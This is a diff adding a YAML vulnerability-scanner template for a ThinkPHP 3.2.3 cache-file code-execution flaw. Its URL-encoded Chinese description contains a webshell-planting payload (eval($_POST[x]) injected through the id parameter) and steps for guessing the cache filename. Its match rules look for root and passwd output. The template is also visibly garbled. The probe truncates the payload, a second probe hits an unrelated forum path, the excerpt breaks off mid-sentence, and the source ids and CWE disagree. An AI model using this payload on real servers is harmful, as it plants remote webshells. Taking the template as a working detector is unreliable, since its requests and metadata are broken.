@@ -1,0 +1,154 @@
+Id:
+VulnIde: 'vuln-Tss-20094'
+Name: 'ThinkPHP_3.2.3-5.0.10_缓存函数设计缺陷'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/tp3.2.3/index.php/Home/Index/get?id=%0D%0Aeval'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/forum/topic/99'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ThinkPHP_3.2.3-5.0.10_缓存函数设计缺陷
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EThinkPHP_3.2.3-5.0.10_缓存函数设计缺陷%3C/h1%3E
+  %3Ch2%3EAffected Version%3C/h2%3E
+  %3Cul%3E
+  %3Cli%3EThinkPHP_3.2.3-5.0.10%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3EPoC%3C/h2%3E
+  %3Cp%3E该漏洞复现起来比较复杂，虽然需要同时满足很多条件才可以导致GetShell，不过风险确实存在，对于黑客来说任何一点细微的风险都有可能是整个攻击链条中重要的一环。%3C/p%3E
+  %3Cp%3E根据先知论坛上dalao的讨论，触发代码执行漏洞至少需要同时满足以下条件：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E
+  %3Col%3E
+  %3Cli%3E开启缓存功能%3C/li%3E
+  %3C/ol%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Col start="2"%3E
+  %3Cli%3E缓存文件所在目录可以从浏览器直接访问%3C/li%3E
+  %3C/ol%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Col start="3"%3E
+  %3Cli%3E需要能够猜解出缓存的文件名（文件名生成有一定规律）%3C/li%3E
+  %3C/ol%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Col start="4"%3E
+  %3Cli%3E同时可以控制缓存文件里的内容（比如通过写入到数据库进而生成缓存文件）%3C/li%3E
+  %3C/ol%3E
+  %3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E个人在复现这个漏洞的时候发现 5.0.x 版本的 TP 并不能直接访问到缓存文件所在的目录，所以默认情况下不能触发该漏洞。在 3.2.x 版本是可以直接从浏览器访问到缓存文件的。%3C/p%3E
+  %3Cp%3E为了触发TP 3.2.3 Demo 的 GetShell 漏洞，先发起如下请求：%3C/p%3E
+  %3Cp%3Ehttp://localhost/tp3.2.3/index.php/Home/Index/get?id=%0D%0Aeval($_POST[x]);//%3C/p%3E
+  %3Cp%3E下一步需要对缓存的文件名进行猜解，文件名的生成规则是缓存的key的MD5，所以黑盒情况下可以先算一些关键词的MD5，然后批量HEAD请求，发现响应200则说明存在这个缓存文件，或者结合源代码泄露漏洞进行利用，在这里我们直接从源码文件看到生成的文件：%3C/p%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270449354354.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E文件名 也正是 缓存
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-64560）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164560
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270449354354.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270449601392.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP_3.2.3-5.0.10_缓存函数设计缺陷
+    Description: |
+      【语料描述】ThinkPHP_3.2.3-5.0.10_缓存函数设计缺陷
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EThinkPHP_3.2.3-5.0.10_缓存函数设计缺陷%3C/h1%3E
+      %3Ch2%3EAffected Version%3C/h2%3E
+      %3Cul%3E
+      %3Cli%3EThinkPHP_3.2.3-5.0.10%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3EPoC%3C/h2%3E
+      %3Cp%3E该漏洞复现起来比较复杂，虽然需要同时满足很多条件才可以导致GetShell，不过风险确实存在，对于黑客来说任何一点细微的风险都有可能是整个攻击链条中重要的一环。%3C/p%3E
+      %3Cp%3E根据先知论坛上dalao的讨论，触发代码执行漏洞至少需要同时满足以下条件：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E
+      %3Col%3E
+      %3Cli%3E开启缓存功能%3C/li%3E
+      %3C/ol%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Col start="2"%3E
+      %3Cli%3E缓存文件所在目录可以从浏览器直接访问%3C/li%3E
+      %3C/ol%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Col start="3"%3E
+      %3Cli%3E需要能够猜解出缓存的文件名（文件名生成有一定规律）%3C/li%3E
+      %3C/ol%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Col start="4"%3E
+      %3Cli%3E同时可以控制缓存文件里的内容（比如通过写入到数据库进而生成缓存文件）%3C/li%3E
+      %3C/ol%3E
+      %3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E个人在复现这个漏洞的时候发现 5.0.x 版本的 TP 并不能直接访问到缓存文件所在的目录，所以默认情况下不能触发该漏洞。在 3.2.x 版本是可以直接从浏览器访问到缓存文件的。%3C/p%3E
+      %3Cp%3E为了触发TP 3.2.3 Demo 的 GetShell 漏洞，先发起如下请求：%3C/p%3E
+      %3Cp%3Ehttp://localhost/tp3.2.3/index.php/Home/Index/get?id=%0D%0Aeval($_POST[x]);//%3C/p%3E
+      %3Cp%3E下一步需要对缓存的文件名进行猜解，文件名的生成规则是缓存的key的MD5，所以黑盒情况下可以先算一些关键词的MD5，然后批量HEAD请求，发现响应200则说明存在这个缓存文件，或者结合源代码泄露漏洞进行利用，在这里我们直接从源码文件看到生成的文件：%3C/p%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270449354354.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E文件名 也正是 缓存
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-64560）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-64560)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-64560). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
